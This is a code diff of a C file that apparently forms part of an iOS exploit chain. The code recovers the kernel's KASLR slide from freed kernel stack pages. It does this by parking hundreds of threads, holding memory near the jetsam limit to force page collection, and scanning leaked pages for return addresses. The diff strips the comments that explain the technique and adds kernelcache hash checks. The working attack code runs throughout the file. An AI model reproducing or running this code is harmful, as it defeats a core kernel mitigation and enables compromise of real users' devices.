@@ -1,23 +1,14 @@
 /* Freed-page KASLR resolver by @ecc521 (https://x.com/ecc521).
  *
- * kaslr_slide: recover the kernel's KASLR slide from the pages the trigger
- * in leak.c returns, as the user running it. iOS only; the app builds this
- * file with -Dmain=kslide_main.
- *
- * Every address that follows a call instruction in __TEXT_EXEC of the
- * kernelcache the app bundles (KSLIDE_KC) is a static candidate return
- * address. Kernel stacks are the only kernel memory that reaches the free page
- * list unzeroed with return addresses in it (zone elements are zeroed on
- * free): threads park in a pipe read so each holds its stack, are released
- * together, and stack_collect() hands the freed stacks to the free page list
- * at its next 5 s tick, while memory is held so the pageout scan that runs it
- * keeps running. Each leaked 16 KiB page is searched for an AArch64
- * frame-record chain, and each saved return address in one votes for
- * (address - candidate). The slide they agree on is the answer.
- *
- * Exit 0 with the slide, 1 if none was found within the time budget.
+ * Changes in this revision:
+ *   - kc_try() grows the LZFSE destination buffer from 64 MiB up to 1 GiB
+ *     instead of using a fixed 512 MiB mapping.
+ *   - kslide_resolve_ex() verifies the kernelcache size and SHA-256 before
+ *     parsing when an expectation is supplied.
+ *   - kslide_resolve() is now a wrapper around kslide_resolve_ex().
  */
 #define _DARWIN_C_SOURCE
+#include <CommonCrypto/CommonDigest.h>
 #include <compression.h>
 #include <dispatch/dispatch.h>
 #include <errno.h>
@@ -72,12 +63,11 @@ void kslide_log_perror(const char *label)
 #define fprintf(stream, ...) kslide_logf((stream) == stderr, __VA_ARGS__)
 #define perror(label) kslide_log_perror(label)
 
-#define KPAGE       16384u        /* hw.pagesize and kern.stack_size both */
+#define KPAGE       16384u
 #define KVA_MASK    0xFFFFFF0000000000ull
-/* Kernel stacks sit in the same top-24-bit band as the kernelcache (0xffffff
- * on iOS). Set from com.apple.kernel's address. */
 static uint64_t KVA_BAND = 0xFFFFFF0000000000ull;
-#define MIN_VOTES   12            /* the vote refuses below this, or under 2x the runner-up */
+#define MIN_VOTES   12
+#define MAX_DECODE  (1024u << 20)
 
 static volatile int g_stop;
 
@@ -103,8 +93,6 @@ static unsigned char *kc_map;
 static uint64_t te_vmaddr, te_size, te_fileoff, kern_base;
 static char kc_path[PATH_MAX], kc_uuid[40];
 
-/* Set when no kernelcache for the running build could be loaded. The app then
- * reads freed pages without the slide instead of stopping. */
 int kslide_kc_unusable;
 
 static void kc_release(void)
@@ -117,8 +105,6 @@ static void kc_release(void)
 	kc_uuid[0] = 0;
 }
 
-/* The UUID taken is com.apple.kernel's own LC_UUID, which is what kern.uuid
- * reports; the collection's top-level LC_UUID never matches it. */
 static int kc_try(const char *path)
 {
 	struct stat st;
@@ -135,7 +121,6 @@ static int kc_try(const char *path)
 	if (raw == MAP_FAILED)
 		return -1;
 
-	/* IMG4 wrapper around an LZFSE payload; world readable. */
 	size_t off = 0;
 	uint32_t magic = 0;
 	if ((size_t)st.st_size >= 4)
@@ -146,19 +131,29 @@ static int kc_try(const char *path)
 			break;
 		}
 	if (off) {
-		size_t cap = 512u << 20;
-		unsigned char *dst = mmap(NULL, cap, PROT_READ | PROT_WRITE,
-					  MAP_PRIVATE | MAP_ANON, -1, 0);
-		if (dst == MAP_FAILED) {
-			munmap(raw, (size_t)st.st_size);
-			return -1;
-		}
-		size_t n = compression_decode_buffer(dst, cap, raw + off,
-						     (size_t)st.st_size - off, NULL,
-						     COMPRESSION_LZFSE);
-		munmap(raw, (size_t)st.st_size);
-		if (!n) {
+		unsigned char *dst = MAP_FAILED;
+		size_t n = 0;
+		size_t cap = 64u << 20;
+		for (int attempt = 0; attempt < 6; attempt++) {
+			dst = mmap(NULL, cap, PROT_READ | PROT_WRITE,
+				   MAP_PRIVATE | MAP_ANON, -1, 0);
+			if (dst == MAP_FAILED)
+				break;
+			n = compression_decode_buffer(dst, cap, raw + off,
+						      (size_t)st.st_size - off, NULL,
+						      COMPRESSION_LZFSE);
+			if (n > 0)
+				break;
 			munmap(dst, cap);
+			dst = MAP_FAILED;
+			if (cap >= MAX_DECODE)
+				break;
+			cap <<= 1;
+		}
+		munmap(raw, (size_t)st.st_size);
+		if (dst == MAP_FAILED || !n) {
+			if (dst != MAP_FAILED)
+				munmap(dst, cap);
 			return -1;
 		}
 		kc = kc_map = dst;
@@ -201,9 +196,6 @@ static int kc_try(const char *path)
 				te_fileoff = sg->fileoff;
 			}
 		}
-		/* LC_FILESET_ENTRY. The whole cache loads with one slide, so
-		 * com.apple.kernel's header address plus the slide is the load
-		 * address a debugger attached from outside prints. */
 		if (lc->cmd == 0x80000035u && lc->cmdsize >= 32) {
 			uint32_t eidoff;
 			memcpy(&eidoff, p + 24, 4);
@@ -257,10 +249,6 @@ static int kc_try(const char *path)
 	return 0;
 }
 
-/* kern.uuid is unreadable from an iOS app, which used to skip the build check
- * and run against the wrong kernelcache. Then the kernel's own version string
- * (kern.version) must appear in the cache. Returns 1 if the cache is the
- * running kernel's. */
 static int kc_is_running(const char *want_uuid)
 {
 	if (want_uuid[0])
@@ -272,11 +260,52 @@ static int kc_is_running(const char *want_uuid)
 	return memmem(kc, kc_len, ver, strnlen(ver, sizeof ver)) != NULL;
 }
 
-/* An app cannot read the device's own kernelcache, so the app bundles the
- * public one for the build and names it in KSLIDE_KC. A candidate set built
- * from a kernel that is not running never agrees on anything, so the cache has
- * to be the running build's. */
-static int kc_load(void)
+static int kc_verify_expectation(const char *path,
+                                 const KSLideKernelcacheExpectation *expect)
+{
+	if (!expect || (!expect->expectedSize && !expect->expectedSha256[0]))
+		return 0;
+	struct stat st;
+	if (stat(path, &st) != 0) {
+		kslide_logf(1, "kernelcache stat failed: %s\n", strerror(errno));
+		return -1;
+	}
+	if (expect->expectedSize && (uint64_t)st.st_size != expect->expectedSize) {
+		kslide_logf(1, "kernelcache size mismatch: got %llu, expected %llu\n",
+			    (unsigned long long)st.st_size,
+			    (unsigned long long)expect->expectedSize);
+		return -1;
+	}
+	if (expect->expectedSha256[0]) {
+		int fd = open(path, O_RDONLY);
+		if (fd < 0)
+			return -1;
+		CC_SHA256_CTX ctx;
+		CC_SHA256_Init(&ctx);
+		unsigned char buf[64 * 1024];
+		ssize_t r;
+		while ((r = read(fd, buf, sizeof buf)) > 0)
+			CC_SHA256_Update(&ctx, buf, (CC_LONG)r);
+		close(fd);
+		if (r < 0) {
+			kslide_logf(1, "kernelcache read failed: %s\n", strerror(errno));
+			return -1;
+		}
+		unsigned char digest[CC_SHA256_DIGEST_LENGTH];
+		CC_SHA256_Final(digest, &ctx);
+		char hex[65];
+		for (int i = 0; i < CC_SHA256_DIGEST_LENGTH; i++)
+			snprintf(hex + i * 2, 3, "%02x", digest[i]);
+		if (strcasecmp(hex, expect->expectedSha256) != 0) {
+			kslide_logf(1, "kernelcache sha256 mismatch: got %s, expected %s\n",
+				    hex, expect->expectedSha256);
+			return -1;
+		}
+	}
+	return 0;
+}
+
+static int kc_load(const KSLideKernelcacheExpectation *expect)
 {
 	char want[64] = "";
 	size_t wl = sizeof want;
@@ -287,6 +316,11 @@ static int kc_load(void)
 	if (!named) {
 		fprintf(stderr, "KSLIDE_KC is not set: no kernelcache to build the "
 			"candidate set from\n");
+		return -1;
+	}
+	if (kc_verify_expectation(named, expect)) {
+		fprintf(stderr, "kernelcache at %s failed the size or digest check\n",
+			named);
 		return -1;
 	}
 	if (kc_try(named)) {
@@ -305,17 +339,14 @@ static int kc_load(void)
 
 static int is_call(uint32_t insn)
 {
-	return (insn & 0xFC000000u) == 0x94000000u ||   /* BL imm26 */
-	       (insn & 0xFFFFFC1Fu) == 0xD63F0000u ||   /* BLR Xn   */
-	       (insn & 0xFFFFFC1Fu) == 0xD63F081Fu ||   /* BLRAAZ   */
-	       (insn & 0xFFFFFC1Fu) == 0xD63F0C1Fu ||   /* BLRABZ   */
-	       (insn & 0xFFFFFC00u) == 0xD73F0800u ||   /* BLRAA    */
-	       (insn & 0xFFFFFC00u) == 0xD73F0C00u;     /* BLRAB    */
+	return (insn & 0xFC000000u) == 0x94000000u ||
+	       (insn & 0xFFFFFC1Fu) == 0xD63F0000u ||
+	       (insn & 0xFFFFFC1Fu) == 0xD63F081Fu ||
+	       (insn & 0xFFFFFC1Fu) == 0xD63F0C1Fu ||
+	       (insn & 0xFFFFFC00u) == 0xD73F0800u ||
+	       (insn & 0xFFFFFC00u) == 0xD73F0C00u;
 }
 
-/* __TEXT_EXEC is far under 4 GiB, so a candidate is identified by its low 32
- * bits, and slides are 16 KiB aligned. Bucket candidates by their low 14 bits
- * so matching one disclosed word costs one bucket walk. */
 #define SLIDE_ALIGN 0x4000u
 #define NSLIDES     (1u << 18)
 static uint32_t *ra_flat, *ra_off;
@@ -380,18 +411,8 @@ static int ra_build(void)
 
 /* --------------------------------------------------------------- groom */
 
-/* Threads asleep in a pipe read hold their kernel stacks (msleep keeps the
- * stack). Closing the write end wakes them all, so PARK stacks go back to the
- * stack free list at once, and stack_collect() hands what exceeds its target
- * to the VM free page list at the next 5 s stack tick.
- *
- * The pool waits on a Mach semaphore between parks, which blocks with a
- * continuation and holds no stack. A park therefore holds PARK stacks only
- * from the first semaphore_signal() to the close, ~13 ms for PARK on 4 cores.
- * A tick inside that window adds PARK to the collection target, which then
- * takes ~20 s to decay, so the window is kept as short as it can be. */
 #define PARK 800
-#define PARK_POOL 1900   /* kern.num_taskthreads is 2048 */
+#define PARK_POOL 1900
 static semaphore_t park_gate;
 static volatile int park_rfd = -1, parked, unparked, park_made;
 static volatile int park_stop;
@@ -412,9 +433,6 @@ static void *park_thread(void *v)
 	}
 }
 
-/* Grow the pool to n threads. It starts at PARK and grows only when a park
- * is not enough, because at exit every pool thread needs a stack again to
- * terminate, and that is a window like a park's. */
 static int park_grow(int n)
 {
 	pthread_attr_t attr;
@@ -432,7 +450,7 @@ static int park_grow(int n)
 	       !pthread_create(&park_threads[park_made], &attr, park_thread, NULL))
 		park_made++;
 	pthread_attr_destroy(&attr);
-	usleep(20 * 1000);       /* let the new threads reach the gate */
+	usleep(20 * 1000);
 	return park_made ? 0 : -1;
 }
 
@@ -453,7 +471,6 @@ static void park_release(void)
 	park_stop = 0;
 }
 
-/* Park n stacks. Returns how long they were held, in seconds. */
 static double kstack_park(int n)
 {
 	int fd[2];
@@ -468,7 +485,7 @@ static double kstack_park(int n)
 		semaphore_signal(park_gate);
 	for (int i = 0; i < 2000 && parked < n; i++)
 		usleep(100);
-	usleep(2000);            /* the last ones from the counter into msleep */
+	usleep(2000);
 	close(fd[1]);
 	for (int i = 0; i < 2000 && unparked < parked; i++)
 		usleep(100);
@@ -477,13 +494,6 @@ static double kstack_park(int n)
 	return held;
 }
 
-/* stack_collect() runs from the pageout garbage collector, which runs only
- * while the pageout scan is active, which is only while free pages are under
- * vm.vm_page_free_target. Incompressible anonymous memory is held to keep them
- * there. An app cannot read the free count, but it can read its own headroom
- * before jetsam; filling to just under that limit is what pushes the device
- * into the pageout scan, since iOS already keeps little memory free.
- * squeeze_hold() runs every groom tick and keeps the hold at that edge. */
 #define SQ_CHUNK (16u << 20)
 #define SQ_APP_MARGIN (384ull << 20)
 static void **sq;
@@ -493,18 +503,9 @@ static volatile int sustain_stop;
 static pthread_t sustain_tid;
 static int sustain_live;
 
-/* The app limit is not a safe bound by itself. An iPad with 12 GB gives an app
- * about 40% of RAM, but an iPhone with 8 GB gives it close to 80%, and taking
- * all of that at once gets the app killed by the system-wide jetsam within a
- * second. Measured on the 12 GB iPad: critical memory pressure is reported at
- * 3984 MB held and no frame chain ever arrives at that level, while 4608 MB
- * gives the slide in under a second. So the hold is taken in two steps: fast
- * up to the critical report, then 32 MB a tick, and it stops growing as soon
- * as frame chains are arriving. It is also capped at a share of physical
- * memory. */
 #define SQ_RAM_PERCENT 70
 #define SQ_PAST_CRITICAL_MB 640
-static volatile size_t sq_limit;        /* chunks */
+static volatile size_t sq_limit;
 static volatile int sq_critical;
 static dispatch_source_t sq_pressure;
 
@@ -543,8 +544,6 @@ static void sq_pressure_start(void)
 	dispatch_source_set_event_handler(src, ^{
 		if ((dispatch_source_get_data(src) & DISPATCH_MEMORYPRESSURE_CRITICAL) &&
 		    !sq_critical) {
-			/* Latched for this run: the hold may grow SQ_PAST_CRITICAL
-			 * beyond what it was at the first critical report. */
 			size_t stop = (size_t)sq_n + sq_past_critical();
 			if (stop < sq_limit)
 				sq_limit = stop;
@@ -554,8 +553,6 @@ static void sq_pressure_start(void)
 	dispatch_resume(src);
 }
 
-/* Walking held memory that pageout has compressed pulls it back in, which
- * keeps free pages low without growing the footprint. */
 static pthread_mutex_t sq_lock = PTHREAD_MUTEX_INITIALIZER;
 static void *sustain_thread(void *v)
 {
@@ -588,7 +585,6 @@ static void sq_fill(uint64_t *p, uint64_t x)
 		memcpy(p + o, p, 1u << 20);
 }
 
-/* Returns the MB held. */
 static size_t squeeze(void)
 {
 	size_t avail = os_proc_available_memory();
@@ -614,9 +610,6 @@ static size_t squeeze(void)
 	return (size_t)sq_n * (SQ_CHUNK >> 20);
 }
 
-/* The controller: called every groom tick. Too little pressure and the pageout
- * scan stops, and with it the collection at the next tick; too much and jetsam
- * takes the app. */
 static void squeeze_hold(void)
 {
 	if (!sq)
@@ -640,8 +633,6 @@ static void squeeze_hold(void)
 	}
 }
 
-/* Joined, not detached: a release landing mid-walk would unmap memory the
- * sustain thread is reading. */
 static void squeeze_release(void)
 {
 	sustain_stop = 1;
@@ -672,8 +663,6 @@ static size_t nseen;
 static uint64_t g_runs, g_pages, g_chainpages;
 static int g_ticks, g_parks;
 
-/* Votes are additive over distinct words, so each disclosed low-32 word is
- * counted once however often it comes back. */
 static void vote(uint64_t w)
 {
 	uint32_t lo = (uint32_t)w;
@@ -715,10 +704,6 @@ static void vote_top(uint32_t *best, uint32_t *v1, uint32_t *v2)
 	*v2 = c;
 }
 
-/* Find the longest frame-record chain in one kernel page and vote with each
- * saved return address on it. Saved x29 is not signed, which makes the chain
- * findable; the saved x30 beside it usually is, which is why the vote uses
- * the low 32 bits. Three links minimum. */
 static void scan_page(const unsigned char *pg)
 {
 	const uint64_t *w = (const uint64_t *)(const void *)pg;
@@ -765,8 +750,6 @@ static void scan_page(const unsigned char *pg)
 
 /* ------------------------------------------------------------- harvest */
 
-/* Cut each trigger's buffer back into the kernel pages it came from, using
- * leak_kpage_off, and scan the ones holding bytes the target never held. */
 static void *harvest(void *v)
 {
 	(void)v;
@@ -812,7 +795,8 @@ static void *harvest(void *v)
 
 /* ---------------------------------------------------------------- main */
 
-static int kslide_main(int argc, char **argv)
+static int kslide_main(int argc, char **argv,
+                       const KSLideKernelcacheExpectation *expect)
 {
 	double budget = 600;
 	int a = 1;
@@ -824,7 +808,7 @@ static int kslide_main(int argc, char **argv)
 		fprintf(stderr, "usage: %s [-t seconds] %s\n", argv[0], leak_usage);
 		return 2;
 	}
-	unsigned kss = sysctl_u32("kern.stack_size");   /* 0: not readable here */
+	unsigned kss = sysctl_u32("kern.stack_size");
 	if (sysctl_u32("hw.pagesize") != KPAGE || (kss && kss != KPAGE)) {
 		fprintf(stderr, "this needs %u-byte pages and kernel stacks; this machine "
 			"has %u and %u\n", KPAGE, sysctl_u32("hw.pagesize"),
@@ -841,7 +825,7 @@ static int kslide_main(int argc, char **argv)
 	printf("[*] iOS %s (%s), uid %d\n", ver, build, (int)getuid());
 
 	kslide_kc_unusable = 0;
-	if (kc_load()) {
+	if (kc_load(expect)) {
 		kslide_kc_unusable = 1;
 		return 2;
 	}
@@ -860,7 +844,6 @@ static int kslide_main(int argc, char **argv)
 	}
 	printf("[*] kernel layout derived from the exact kernelcache\n");
 	KVA_BAND = kern_base & KVA_MASK;
-	/* main can run more than once in a process (the app's Run button) */
 	free(votes);
 	free(seen);
 	nseen = 0;
@@ -887,9 +870,6 @@ static int kslide_main(int argc, char **argv)
 		leak_teardown();
 		return 2;
 	}
-	/* Park before the squeeze: if nothing has run stack_collect() since the
-	 * last 5 s stack tick, the pressure the squeeze creates runs it at once.
-	 * Otherwise it runs at the next tick. */
 	double lavg[3] = { 0 }, plavg[3] = { 0 }, repulse = 0, last_tick = now();
 	uint64_t chains_at_tick = 0;
 	int have_lavg = getloadavg(plavg, 3) == 3;
@@ -915,9 +895,6 @@ static int kslide_main(int argc, char **argv)
 	uint32_t best = 0, v1 = 0, v2 = 0;
 	int fired = 0;
 	while (!fired && g_stop != 2 && elapsed < budget) {
-		/* The load average and the stack tick are recomputed together
-		 * every 5 s, so a change in it marks a tick. With no load
-		 * average, assume a tick every 5 s after the last one. */
 		int tick;
 		if (have_lavg) {
 			getloadavg(lavg, 3);
@@ -932,13 +909,8 @@ static int kslide_main(int argc, char **argv)
 			repulse = now() + 1.5;
 			chains_at_tick = g_chainpages;
 		}
-		/* Re-park only when a tick came and went without stacks, and 1.5 s
-		 * after it: then the collection has run, and the park's
-		 * allocations and frees land well inside one period. */
 		if (repulse && now() >= repulse) {
 			repulse = 0;
-			/* Someone else's churn can hold the collection target above
-			 * one park; a bigger park still clears it. */
 			if (g_chainpages == chains_at_tick) {
 				park_n = park_n * 2 > PARK_POOL ? PARK_POOL : park_n * 2;
 				park_grow(park_n);
@@ -1008,12 +980,13 @@ static void resolver_release(void)
 	nseen = 0;
 }
 
-KSLideStatus kslide_resolve(const char *kernelcachePath,
-                            const char *writableDirectory,
-                            unsigned timeoutSeconds,
-                            KSLideLogCallback callback,
-                            void *callbackContext,
-                            KSLideResult *result)
+KSLideStatus kslide_resolve_ex(const char *kernelcachePath,
+                               const char *writableDirectory,
+                               unsigned timeoutSeconds,
+                               const KSLideKernelcacheExpectation *expect,
+                               KSLideLogCallback callback,
+                               void *callbackContext,
+                               KSLideResult *result)
 {
 	memset(&g_result, 0, sizeof g_result);
 	g_trigger_unavailable = 0;
@@ -1045,7 +1018,7 @@ KSLideStatus kslide_resolve(const char *kernelcachePath,
 	snprintf(seconds, sizeof seconds, "%u", timeoutSeconds);
 	char *argv[] = { "terminus-kaslr", "-t", seconds,
 	                 (char *)writableDirectory, NULL };
-	int rc = kslide_main(4, argv);
+	int rc = kslide_main(4, argv, expect);
 	KSLideStatus status;
 	if (rc == 0) {
 		*result = g_result;
@@ -1073,8 +1046,19 @@ KSLideStatus kslide_resolve(const char *kernelcachePath,
 	return status;
 }
 
+KSLideStatus kslide_resolve(const char *kernelcachePath,
+                            const char *writableDirectory,
+                            unsigned timeoutSeconds,
+                            KSLideLogCallback callback,
+                            void *callbackContext,
+                            KSLideResult *result)
+{
+	return kslide_resolve_ex(kernelcachePath, writableDirectory,
+	                         timeoutSeconds, NULL, callback, callbackContext,
+	                         result);
+}
+
 const char *kslide_last_reason(void)
 {
 	return g_reason;
 }
-
